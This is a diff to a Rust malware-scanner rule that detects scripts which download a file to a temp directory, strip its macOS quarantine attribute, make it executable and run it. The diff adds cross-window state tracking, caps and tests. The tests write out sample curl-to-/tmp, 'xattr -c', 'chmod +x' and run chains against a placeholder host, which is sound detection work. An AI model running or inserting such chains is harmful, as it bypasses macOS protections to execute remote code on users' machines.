@@ -3,7 +3,7 @@
 //! on the `suspicious-strings` scan, so the file is read once; script text
 //! only, never a binary's scattered strings.
 
-use super::strings::{can_stream, is_documentation, scan_hits};
+use super::strings::{can_stream, is_documentation, scan_hits, STREAM_OVERLAP};
 use super::{shown_text, Rule, RuleOutcome};
 use crate::context::ScanContext;
 use crate::model::{MatchedSignal, SignalCategory};
@@ -20,8 +20,12 @@ const MAX_COMMANDS: usize = 50_000;
 const MAX_COMMAND_BYTES: usize = 16 * 1024;
 /// `sh -c` / `do shell script` nesting followed.
 const MAX_DEPTH: usize = 3;
-/// Each of downloads, strips, chmods and runs tracked per window.
+/// Each of downloads, strips, chmods and runs tracked across the whole scan;
+/// past it the oldest is dropped.
 const MAX_TRACKED: usize = 256;
+/// Bytes of one tracked path; a longer one is not tracked. With `MAX_TRACKED`
+/// this bounds the carried state to 1 MiB of paths plus the variables.
+const MAX_ENTRY: usize = 1024;
 /// Wrapper commands (`sudo`, `env`, …) peeled off one command.
 const MAX_PREFIXES: usize = 8;
 /// Shell variables remembered; further new names are ignored.
@@ -30,8 +34,10 @@ const MAX_VARS: usize = 64;
 const MAX_CANDIDATES: usize = 4;
 /// Texts one token fans out to through variable candidates.
 const MAX_VARIANTS: usize = 8;
-/// Command bytes re-run for extra variants per scan; past it commands run once
-/// on their raw tokens.
+/// Variant combinations one command runs under, across its tokens.
+const MAX_COMBOS: usize = 2 * MAX_VARIANTS;
+/// Command bytes re-run for extra variants per window; past it commands run
+/// once on their raw tokens.
 const MAX_FAN_BYTES: usize = 8 * 1024 * 1024;
 /// Bytes of a variable name; longer names are never tracked.
 const MAX_VAR_NAME: usize = 64;
@@ -43,17 +49,39 @@ const MAX_EXPANDED: usize = 4096;
 /// Directory prefixes a legitimate installer's own binary is never run from.
 const TEMP_PREFIXES: [&str; 3] = ["/tmp/", "/private/tmp/", "/var/tmp/"];
 
-/// The strongest match so far; weight 0 means none.
+/// The strongest match so far (weight 0 means none), and the chain state
+/// carried from one streamed window to the next (§5.2, #473).
 #[derive(Clone, Default)]
 pub(super) struct StripHits {
     weight: i32,
     target: String,
+    state: Chain,
+    /// The file is not script text, so `evaluate` ignores the result and
+    /// `scan` does nothing.
+    off: bool,
 }
 
-#[derive(Default)]
+impl StripHits {
+    /// Hits that scan only if `evaluate` can use the result for `ctx`.
+    pub(super) fn for_ctx(ctx: &ScanContext) -> Self {
+        StripHits {
+            off: is_documentation(ctx) || !is_script_text(ctx),
+            ..Default::default()
+        }
+    }
+
+    /// Whether tracked state was dropped for a cap, so a missing match is
+    /// "could not check", not "clean".
+    fn lost(&self) -> bool {
+        let s = &self.state;
+        s.overflow_dl || ((s.overflow_other || s.overflow_vars) && s.saw_download)
+    }
+}
+
+#[derive(Clone, Default)]
 struct Chain {
-    /// Normalised download target, and whether it is in a temp dir.
-    downloads: Vec<(String, bool)>,
+    /// Normalised download targets in a temp dir.
+    downloads: Vec<String>,
     strips: Vec<String>,
     chmods: Vec<String>,
     /// Normalised path run, and whether it got arguments.
@@ -70,6 +98,15 @@ struct Chain {
     mktemps: usize,
     /// The current command's `cd` reached a temp dir in some variant.
     cd_temp: bool,
+    /// A temp-dir download was dropped for a cap.
+    overflow_dl: bool,
+    /// A strip, chmod or run was dropped for a cap.
+    overflow_other: bool,
+    /// A temp-dir download, or one to an unresolved `$VAR`, was seen, so a
+    /// dropped step or variable could have mattered.
+    saw_download: bool,
+    /// A variable name was not tracked (`MAX_VARS`, `MAX_VAR_NAME`).
+    overflow_vars: bool,
 }
 
 /// Values `$name` may take: the assigned candidates, and for `TMPDIR` also
@@ -169,6 +206,7 @@ fn record_assignments(words: &[String], chain: &mut Chain) {
             continue;
         };
         if name.len() > MAX_VAR_NAME {
+            chain.overflow_vars = true;
             continue;
         }
         let value = truncate(value, MAX_VAR_VALUE).to_string();
@@ -181,40 +219,60 @@ fn record_assignments(words: &[String], chain: &mut Chain) {
             }
         } else if chain.vars.len() < MAX_VARS {
             chain.vars.push((name.to_string(), vec![value]));
+        } else {
+            chain.overflow_vars = true;
         }
     }
 }
 
-/// Whether `bytes` holds `needle`.
-fn has(bytes: &[u8], needle: &[u8]) -> bool {
-    bytes.windows(needle.len()).any(|w| w == needle)
-}
-
-/// Analyses one window for the chain and keeps the strongest match in `hits`.
-pub(super) fn scan(bytes: &[u8], hits: &mut StripHits) {
-    if !has(bytes, b"xattr") || !(has(bytes, b"curl") || has(bytes, b"wget")) {
+/// Analyses one window for the chain, carrying state in `hits` so steps in
+/// different windows pair up, and keeps the strongest match.
+pub(super) fn scan(bytes: &[u8], is_first: bool, is_last: bool, hits: &mut StripHits) {
+    if hits.off {
         return;
     }
-    if let Some((weight, target)) = analyse(&String::from_utf8_lossy(bytes)) {
+    let bytes = whole_lines(bytes, is_first, is_last);
+    let state = &mut hits.state;
+    // The command and fan-out budgets are per window.
+    state.commands = 0;
+    state.fan_bytes = 0;
+    run_text(&String::from_utf8_lossy(bytes), 0, state);
+    if let Some((weight, target)) = best_match(state) {
         if weight > hits.weight {
-            *hits = StripHits { weight, target };
+            hits.weight = weight;
+            hits.target = target;
         }
     }
 }
 
-/// Weight and target of the strongest chain in script `text`.
-fn analyse(text: &str) -> Option<(i32, String)> {
-    let mut chain = Chain::default();
-    run_text(text, 0, &mut chain);
-    best_match(&chain)
+/// `bytes` without the partial line at a window edge that is not a real
+/// input edge, when that line is shorter than `STREAM_OVERLAP`: the
+/// neighbouring window then replays it whole. A longer one, or a window with
+/// no newline, is kept as is, since no window would see it whole.
+fn whole_lines(bytes: &[u8], is_first: bool, is_last: bool) -> &[u8] {
+    let mut out = bytes;
+    if !is_first {
+        if let Some(i) = out.iter().position(|&b| b == b'\n') {
+            if i < STREAM_OVERLAP {
+                out = &out[i + 1..];
+            }
+        }
+    }
+    if !is_last {
+        if let Some(i) = out.iter().rposition(|&b| b == b'\n') {
+            if out.len() - i - 1 < STREAM_OVERLAP {
+                out = &out[..=i];
+            }
+        }
+    }
+    out
 }
 
 /// Weight and target of the strongest chain recorded in `chain`.
 fn best_match(chain: &Chain) -> Option<(i32, String)> {
     let mut best: Option<(i32, String)> = None;
-    for (target, in_temp) in &chain.downloads {
-        if !in_temp
-            || !chain.strips.iter().any(|s| same(s, target))
+    for target in &chain.downloads {
+        if !chain.strips.iter().any(|s| same(s, target))
             || !chain.chmods.iter().any(|c| same(c, target))
         {
             continue;
@@ -580,9 +638,35 @@ fn has_args(rest: &[String]) -> bool {
 
 const SUDO_ARG_FLAGS: [&str; 8] = ["-u", "-g", "-h", "-p", "-C", "-r", "-t", "-U"];
 
-/// Runs `piece` once per variable-candidate variant: variant `i` takes each
-/// token's `i`-th text (wrapping), so every candidate of a rebound variable
-/// is tried and no assignment can hide a step.
+/// Index choices (one per token) tried for a command: first every candidate
+/// of each token (index `i` for all, wrapping), then the cross product of the
+/// tokens' variants, until `MAX_COMBOS`. Never empty.
+fn combos(per: &[Vec<String>]) -> Vec<Vec<usize>> {
+    let n = per.iter().map(Vec::len).max().unwrap_or(1);
+    let mut out: Vec<Vec<usize>> = (0..n)
+        .map(|i| per.iter().map(|p| i % p.len()).collect())
+        .collect();
+    let varying: Vec<usize> = (0..per.len()).filter(|&t| per[t].len() > 1).collect();
+    let mut odo = vec![0usize; per.len()];
+    // At most `n` of the combinations visited repeat an index-paired one.
+    while out.len() < MAX_COMBOS && !varying.is_empty() {
+        if !out.contains(&odo) {
+            out.push(odo.clone());
+        }
+        let Some(&t) = varying.iter().rev().find(|&&t| odo[t] + 1 < per[t].len()) else {
+            break;
+        };
+        odo[t] += 1;
+        for &u in varying.iter().filter(|&&u| u > t) {
+            odo[u] = 0;
+        }
+    }
+    out
+}
+
+/// Runs `piece` once per combination of variable-candidate variants (see
+/// [`combos`]), so every candidate of a rebound variable, and every pairing
+/// of two variables in one command, is tried and no assignment can hide a step.
 fn run_command(piece: &str, depth: usize, chain: &mut Chain) {
     let piece = truncate(piece, MAX_COMMAND_BYTES);
     let toks = tokens(piece);
@@ -595,12 +679,14 @@ fn run_command(piece: &str, depth: usize, chain: &mut Chain) {
     };
     // Each extra variant is charged to the command and byte budgets.
     let room = MAX_COMMANDS.saturating_sub(chain.commands);
-    let n = per.iter().map(Vec::len).max().unwrap_or(1).min(1 + room);
+    let mut picks = combos(&per);
+    picks.truncate(1 + room);
+    let n = picks.len();
     chain.commands += n - 1;
     chain.fan_bytes += piece.len() * (n - 1);
     chain.cd_temp = false;
-    for i in 0..n {
-        let variant = per.iter().map(|p| p[i % p.len()].clone()).collect();
+    for pick in picks {
+        let variant = per.iter().zip(&pick).map(|(p, &i)| p[i].clone()).collect();
         run_tokens(variant, depth, chain);
     }
 }
@@ -678,30 +764,67 @@ fn run_tokens(mut toks: Vec<String>, depth: usize, chain: &mut Chain) {
         "curl" | "wget" => {
             for target in download_targets(&word, args) {
                 let target = norm(&target);
-                let temp = in_temp(&target) || (chain.cwd_temp && is_relative(&target));
-                push_capped(&mut chain.downloads, (target, temp));
+                if target.contains('$') {
+                    chain.saw_download = true;
+                }
+                if in_temp(&target) || (chain.cwd_temp && is_relative(&target)) {
+                    chain.saw_download = true;
+                    let size = target.len();
+                    push_capped(&mut chain.downloads, target, size, &mut chain.overflow_dl);
+                }
             }
         }
         "xattr" => {
-            for path in strip_paths(args) {
-                push_capped(&mut chain.strips, norm(&path));
+            for path in strip_paths(args)
+                .iter()
+                .map(|p| norm(p))
+                .filter(|p| pairable(p))
+            {
+                let size = path.len();
+                push_capped(&mut chain.strips, path, size, &mut chain.overflow_other);
             }
         }
         "chmod" => {
-            for path in chmod_paths(args) {
-                push_capped(&mut chain.chmods, norm(&path));
+            for path in chmod_paths(args)
+                .iter()
+                .map(|p| norm(p))
+                .filter(|p| pairable(p))
+            {
+                let size = path.len();
+                push_capped(&mut chain.chmods, path, size, &mut chain.overflow_other);
             }
         }
         _ => {
             if first.contains('/') || first.starts_with('$') {
-                push_capped(&mut chain.runs, (norm(first), has_args(args)));
+                let path = norm(first);
+                if pairable(&path) {
+                    let size = path.len();
+                    let run = (path, has_args(args));
+                    push_capped(&mut chain.runs, run, size, &mut chain.overflow_other);
+                }
             }
         }
     }
 }
 
-fn push_capped<T>(v: &mut Vec<T>, item: T) {
-    if v.len() < MAX_TRACKED {
+/// Whether a step on normalised `p` could pair with a tracked download: it
+/// is in a temp dir, relative (basename match) or holds an unresolved `$VAR`.
+/// Other paths would only crowd the capped lists.
+fn pairable(p: &str) -> bool {
+    in_temp(p) || is_relative(p) || p.contains('$')
+}
+
+/// Adds `item` (of `size` path bytes) unless already held. Past `MAX_ENTRY`
+/// it is not kept; at `MAX_TRACKED` the oldest entry goes. Either sets
+/// `overflowed`.
+fn push_capped<T: PartialEq>(v: &mut Vec<T>, item: T, size: usize, overflowed: &mut bool) {
+    if size > MAX_ENTRY {
+        *overflowed = true;
+    } else if !v.contains(&item) {
+        if v.len() >= MAX_TRACKED {
+            v.remove(0);
+            *overflowed = true;
+        }
         v.push(item);
     }
 }
@@ -717,7 +840,12 @@ fn run_shell(args: &[String], depth: usize, chain: &mut Chain) {
             return;
         }
         if !a.starts_with('-') {
-            push_capped(&mut chain.runs, (norm(a), has_args(&args[i + 1..])));
+            let path = norm(a);
+            if pairable(&path) {
+                let size = path.len();
+                let run = (path, has_args(&args[i + 1..]));
+                push_capped(&mut chain.runs, run, size, &mut chain.overflow_other);
+            }
             return;
         }
     }
@@ -920,7 +1048,15 @@ impl Rule for QuarantineStripRule {
             ctx.mark_incomplete(self.id());
         }
         let hits = &hits.strip;
-        if hits.weight == 0 || is_documentation(ctx) || !is_script_text(ctx) {
+        let script = !is_documentation(ctx) && is_script_text(ctx);
+        // A dropped step could have made a stronger chain than the one found.
+        if script && hits.lost() && hits.weight < WEIGHT_NO_ARGS {
+            ctx.mark_incomplete(self.id());
+            if hits.weight == 0 {
+                return Err(RuleOutcome::NotApplicable);
+            }
+        }
+        if hits.weight == 0 || !script {
             return if *ok {
                 Ok(None)
             } else {
@@ -952,6 +1088,12 @@ impl Rule for QuarantineStripRule {
 #[cfg(test)]
 mod tests {
     use super::*;
+
+    fn analyse(text: &str) -> Option<(i32, String)> {
+        let mut hits = StripHits::default();
+        scan(text.as_bytes(), true, true, &mut hits);
+        (hits.weight > 0).then_some((hits.weight, hits.target))
+    }
 
     fn weight(text: &str) -> i32 {
         analyse(text).map_or(0, |(w, _)| w)
@@ -1292,7 +1434,7 @@ mod tests {
         run_text(&text, 0, &mut chain);
         assert!(chain.fan_bytes > 0);
         assert!(chain.commands <= MAX_COMMANDS);
-        assert!(chain.fan_bytes <= MAX_FAN_BYTES + MAX_VARIANTS * MAX_COMMAND_BYTES);
+        assert!(chain.fan_bytes <= MAX_FAN_BYTES + MAX_COMBOS * MAX_COMMAND_BYTES);
     }
 
     /// With the fan-out budget spent, commands run once on their raw tokens.
@@ -1516,6 +1658,327 @@ mod tests {
         // A later step on another path is not the chain.
         let other = "curl --output-dir /tmp/d -O https://example.invalid/tool; xattr -c /tmp/tool; chmod +x /tmp/tool; /tmp/tool";
         assert_eq!(weight(other), 0);
+    }
+
+    /// `--output-dir $D -o $F` with several values each is tried crossed, not
+    /// paired by index.
+    #[test]
+    fn cross_pairing() {
+        let head = "D=/var/tmp\nD=$HOME\nF=x\nF=y\ncurl --output-dir $D -o $F U\n";
+        // Only D's first value with F's second names this file.
+        let hit = format!("{head}xattr -c /var/tmp/y; chmod +x /var/tmp/y; /var/tmp/y");
+        assert_eq!(weight(&hit), 15);
+        let miss = format!("{head}xattr -c /var/tmp/z; chmod +x /var/tmp/z; /var/tmp/z");
+        assert_eq!(weight(&miss), 0);
+        // Index-paired values are still tried.
+        let paired = format!("{head}xattr -c /var/tmp/x; chmod +x /var/tmp/x; /var/tmp/x");
+        assert_eq!(weight(&paired), 15);
+    }
+
+    /// The product of many-valued tokens stays within `MAX_COMBOS`, and every
+    /// token's every value is still tried.
+    #[test]
+    fn combo_cap() {
+        let per: Vec<Vec<String>> = (0..6).map(|_| v(&["a", "b", "c", "d"])).collect();
+        let picks = combos(&per);
+        assert_eq!(picks.len(), MAX_COMBOS);
+        for t in 0..per.len() {
+            for i in 0..4 {
+                assert!(picks.iter().any(|p| p[t] == i), "token {t} value {i}");
+            }
+        }
+        let mut seen = picks.clone();
+        seen.sort();
+        seen.dedup();
+        assert_eq!(seen.len(), picks.len());
+        assert_eq!(combos(&[]).len(), 1);
+        assert_eq!(combos(&[v(&["a"]), v(&["b"])]).len(), 1);
+    }
+
+    /// A binary or documentation file never runs the strip scan.
+    #[test]
+    fn binary_not_scanned() {
+        let mut body = vec![0xcf, 0xfa, 0xed, 0xfe, 0, 0, 0, 0];
+        body.extend_from_slice(format!("\n{CHAIN}/tmp/x\n").as_bytes());
+        let ctx = ScanContext::from_embedded_bytes("x.bin", body, false);
+        let (hits, _) = scan_hits(&ctx).expect("scanned");
+        assert!(hits.strip.off);
+        assert!(hits.strip.state.downloads.is_empty());
+        assert_eq!(hits.strip.weight, 0);
+        let text = format!("#!/bin/sh\n{CHAIN}/tmp/x\n").into_bytes();
+        let ctx = ScanContext::from_embedded_bytes("x.sh", text, false);
+        let (hits, _) = scan_hits(&ctx).expect("scanned");
+        assert_eq!(hits.strip.weight, 15);
+    }
+
+    /// Filler a window carries between steps: no `curl`, `xattr` or `=`.
+    fn filler() -> String {
+        "echo padding line\n".repeat(200)
+    }
+
+    /// Feeds `windows` to [`scan`] in order, with partial lines at inner edges.
+    fn stream(windows: &[String]) -> StripHits {
+        let mut hits = StripHits::default();
+        for (i, w) in windows.iter().enumerate() {
+            let (first, last) = (i == 0, i + 1 == windows.len());
+            // Real windows are cut mid-line at a non-real edge.
+            let cut = format!(
+                "{}{w}{}",
+                if first { "" } else { "cut-start\n" },
+                if last { "" } else { "\ncut-end" }
+            );
+            scan(cut.as_bytes(), first, last, &mut hits);
+        }
+        hits
+    }
+
+    /// Download, strip, chmod and run in four windows still make the chain.
+    #[test]
+    fn windows_chain() {
+        let hits = stream(&[
+            "curl -o /tmp/x https://example.invalid/x\n".into(),
+            filler(),
+            "xattr -c /tmp/x\n".into(),
+            filler(),
+            "chmod +x /tmp/x\n".into(),
+            filler(),
+            "/tmp/x\n".into(),
+        ]);
+        assert_eq!(hits.weight, 15);
+        assert_eq!(hits.target, "/tmp/x");
+        // A step missing from every window is no chain.
+        let hits = stream(&[
+            "curl -o /tmp/x https://example.invalid/x\n".into(),
+            filler(),
+            "chmod +x /tmp/x\n/tmp/x\n".into(),
+        ]);
+        assert_eq!(hits.weight, 0);
+        assert!(!hits.lost());
+    }
+
+    /// Assignments and a `cd` made in earlier windows still apply.
+    #[test]
+    fn windows_state() {
+        let hits = stream(&[
+            "STAGE=/tmp/helper\ncd /var/tmp\n".into(),
+            filler(),
+            "curl -o $STAGE https://example.invalid/h\ncurl -O https://example.invalid/y\n".into(),
+            filler(),
+            "xattr -c $STAGE\nchmod +x $STAGE\n$STAGE --go\n".into(),
+        ]);
+        assert_eq!(hits.weight, 10);
+        assert_eq!(hits.target, "/tmp/helper");
+        let hits = stream(&[
+            "cd /tmp\n".into(),
+            filler(),
+            "curl -o y https://example.invalid/y\nxattr -c y\n".into(),
+            filler(),
+            "chmod +x y\n./y\n".into(),
+        ]);
+        assert_eq!(hits.weight, 15);
+    }
+
+    /// Window order does not matter: chmod and run may precede the download,
+    /// and an assignment behind `&&` still applies later.
+    #[test]
+    fn windows_any_order() {
+        let hits = stream(&[
+            "chmod +x /tmp/x\n/tmp/x\n".into(),
+            filler(),
+            "curl -o /tmp/x https://example.invalid/x\nxattr -c /tmp/x\n".into(),
+        ]);
+        assert_eq!(hits.weight, 15);
+        let hits = stream(&[
+            "true && STAGE=/tmp/h\n(cd /tmp; true)\n".into(),
+            filler(),
+            "curl -o $STAGE U\nxattr -c $STAGE\nchmod +x $STAGE\n$STAGE\n".into(),
+        ]);
+        assert_eq!(hits.weight, 15);
+    }
+
+    /// A dropped step could have made a stronger chain, so a weaker match
+    /// found after a drop is marked incomplete; a full-strength one is not.
+    #[test]
+    fn cap_weaker_match() {
+        let junk: String = (0..MAX_TRACKED + 1)
+            .map(|i| format!("curl -o /tmp/j{i} U\n"))
+            .collect();
+        let chain =
+            |p: &str, run: &str| format!("curl -o {p} U\nxattr -c {p}\nchmod +x {p}\n{run}\n");
+        let weaker = format!(
+            "{}{junk}{}",
+            chain("/tmp/a", "/tmp/a"),
+            chain("/tmp/b", "/tmp/b --go")
+        );
+        let ctx = ScanContext::from_embedded_bytes("a.sh", weaker.into_bytes(), false);
+        let sig = QuarantineStripRule.evaluate(&ctx).expect("applicable");
+        assert_eq!(sig.expect("fires").weight, 10);
+        assert!(ctx.marked_incomplete("quarantine-strip-exec"));
+        let full = format!("{junk}{}", chain("/tmp/b", "/tmp/b"));
+        let ctx = ScanContext::from_embedded_bytes("b.sh", full.into_bytes(), false);
+        assert_eq!(
+            QuarantineStripRule.evaluate(&ctx).unwrap().unwrap().weight,
+            15
+        );
+        assert!(!ctx.marked_incomplete("quarantine-strip-exec"));
+    }
+
+    /// A line cut at a window edge is skipped, so a run with arguments split
+    /// after its path is not read as one with none.
+    #[test]
+    fn windows_edge_lines() {
+        let head = "curl -o /tmp/x U\nxattr -c /tmp/x\nchmod +x /tmp/x\n";
+        let mut hits = StripHits::default();
+        scan(format!("{head}/tmp/x ").as_bytes(), true, false, &mut hits);
+        assert_eq!(hits.weight, 0);
+        assert!(hits.state.runs.is_empty());
+        // The overlap replays the line whole at the start of the next window.
+        scan(b"cut\n/tmp/x --go\n", false, true, &mut hits);
+        assert_eq!(hits.weight, 10);
+        // A non-first window starts after its first newline.
+        let mut hits = StripHits::default();
+        scan(b"/tmp/hel\nxattr -c /tmp/x\n", false, true, &mut hits);
+        assert_eq!(hits.state.strips, vec!["/tmp/x".to_string()]);
+        assert_eq!(whole_lines(b"abc", false, true), b"abc");
+        assert_eq!(whole_lines(b"abc", true, false), b"abc");
+        assert_eq!(whole_lines(b"a\nb\nc", false, false), b"b\n");
+    }
+
+    /// A line longer than the overlap is never seen whole, so its edge
+    /// segments are kept: a chain on one such line still matches.
+    #[test]
+    fn windows_long_line() {
+        let long = "true; ".repeat(STREAM_OVERLAP / 6 + 10);
+        let w1 = format!("echo a\ncurl -o /tmp/x U; xattr -c /tmp/x; chmod +x /tmp/x; {long}");
+        let w2 = format!("{long}/tmp/x\n");
+        let mut hits = StripHits::default();
+        scan(w1.as_bytes(), true, false, &mut hits);
+        scan(w2.as_bytes(), false, true, &mut hits);
+        assert_eq!(hits.weight, 15);
+        assert_eq!(whole_lines(long.as_bytes(), false, false), long.as_bytes());
+    }
+
+    /// Unrelated absolute commands do not crowd the lists or mark the scan
+    /// incomplete; ones that could pair are kept.
+    #[test]
+    fn runs_filtered() {
+        let flood: String = (0..300)
+            .map(|i| {
+                format!(
+                    "/usr/local/bin/foo-{i}\nchmod +x /usr/local/bin/foo-{i}\nxattr -c /opt/f{i}\n"
+                )
+            })
+            .collect();
+        let body = format!("curl -o /tmp/dl U\n{flood}");
+        let ctx = ScanContext::from_embedded_bytes("a.sh", body.into_bytes(), false);
+        assert!(QuarantineStripRule.evaluate(&ctx).unwrap().is_none());
+        assert!(!ctx.marked_incomplete("quarantine-strip-exec"));
+        let mut chain = Chain::default();
+        run_text("/tmp/a\n./b\n$C/d\n/opt/e\n", 0, &mut chain);
+        let runs: Vec<&str> = chain.runs.iter().map(|(r, _)| r.as_str()).collect();
+        assert_eq!(runs, ["/tmp/a", "b", "$C/d"]);
+    }
+
+    /// Variable names dropped for `MAX_VARS` make the scan incomplete, never
+    /// clean; a chain through a tracked name still matches.
+    #[test]
+    fn vars_overflow() {
+        let junk: String = (0..MAX_VARS).map(|i| format!("J{i}=/opt/j{i}\n")).collect();
+        let tail = "curl -o $STAGE U\nxattr -c $STAGE\nchmod +x $STAGE\n$STAGE\n";
+        let body = format!("{junk}STAGE=/tmp/h\n{tail}");
+        let ctx = ScanContext::from_embedded_bytes("a.sh", body.into_bytes(), false);
+        let fired = matches!(QuarantineStripRule.evaluate(&ctx), Ok(Some(_)));
+        assert!(fired || ctx.marked_incomplete("quarantine-strip-exec"));
+        let ok = format!("STAGE=/tmp/h\n{junk}{tail}");
+        assert!(eval("b.sh", ok.as_bytes()).is_some());
+    }
+
+    /// The overlap replays steps; they are not tracked twice.
+    #[test]
+    fn windows_overlap() {
+        let w = format!("{CHAIN}/tmp/x\n");
+        let hits = stream(&[w.clone(), w.clone(), w]);
+        assert_eq!(hits.state.downloads.len(), 1);
+        assert_eq!(hits.state.runs.len(), 1);
+        assert_eq!(hits.weight, 15);
+    }
+
+    /// Past `MAX_TRACKED` the oldest entry goes, and that is reported as lost.
+    #[test]
+    fn state_cap() {
+        let junk = |from: usize, n: usize| -> String {
+            (from..from + n)
+                .map(|i| format!("curl -o /tmp/j{i} https://example.invalid/j\n"))
+                .collect()
+        };
+        let hits = stream(&[junk(0, MAX_TRACKED), junk(MAX_TRACKED, 10)]);
+        assert_eq!(hits.state.downloads.len(), MAX_TRACKED);
+        assert_eq!(hits.state.downloads[0], "/tmp/j10");
+        assert!(hits.lost());
+        // Many distinct relative strips before any download are not lost steps.
+        let strips: String = (0..MAX_TRACKED + 5)
+            .map(|i| format!("xattr -c s{i}\n"))
+            .collect();
+        let hits = stream(&[strips]);
+        assert_eq!(hits.state.strips.len(), MAX_TRACKED);
+        assert!(!hits.lost());
+        // A path past `MAX_ENTRY` is not stored.
+        let long = format!("curl -o /tmp/{} U\n", "a".repeat(MAX_ENTRY));
+        let hits = stream(&[long]);
+        assert!(hits.state.downloads.is_empty());
+        assert!(hits.lost());
+    }
+
+    /// Carried state never exceeds its bound, however much a script feeds it.
+    #[test]
+    fn state_bound() {
+        let mut hits = StripHits::default();
+        for round in 0..20 {
+            let w: String = (0..MAX_TRACKED)
+                .map(|i| {
+                    let p = format!("/tmp/{round}-{i}-{}", "p".repeat(900));
+                    format!("curl -o {p} U\nxattr -c {p}\nchmod +x {p}\n{p}\n")
+                })
+                .collect();
+            scan(w.as_bytes(), false, false, &mut hits);
+        }
+        let s = &hits.state;
+        for n in [
+            s.downloads.len(),
+            s.strips.len(),
+            s.chmods.len(),
+            s.runs.len(),
+        ] {
+            assert!(n <= MAX_TRACKED);
+        }
+        let bytes: usize = s
+            .downloads
+            .iter()
+            .chain(&s.strips)
+            .chain(&s.chmods)
+            .map(String::len)
+            .sum::<usize>()
+            + s.runs.iter().map(|(r, _)| r.len()).sum::<usize>();
+        assert!(bytes <= 4 * MAX_TRACKED * MAX_ENTRY);
+        assert!(hits.lost());
+    }
+
+    /// A chain whose download was dropped for a cap is "could not check",
+    /// not "clean"; one that survives still fires.
+    #[test]
+    fn cap_not_clean() {
+        let junk: String = (0..MAX_TRACKED + 1)
+            .map(|i| format!("curl -o /tmp/j{i} U\n"))
+            .collect();
+        let tail = "xattr -c /tmp/x\nchmod +x /tmp/x\n/tmp/x\n";
+        let first = format!("curl -o /tmp/x U\n{junk}{tail}");
+        let ctx = ScanContext::from_embedded_bytes("a.sh", first.into_bytes(), false);
+        assert!(matches!(
+            QuarantineStripRule.evaluate(&ctx),
+            Err(RuleOutcome::NotApplicable)
+        ));
+        let last = format!("{junk}curl -o /tmp/x U\n{tail}");
+        assert!(eval("b.sh", last.as_bytes()).is_some());
     }
 
     fn eval(name: &str, body: &[u8]) -> Option<MatchedSignal> {
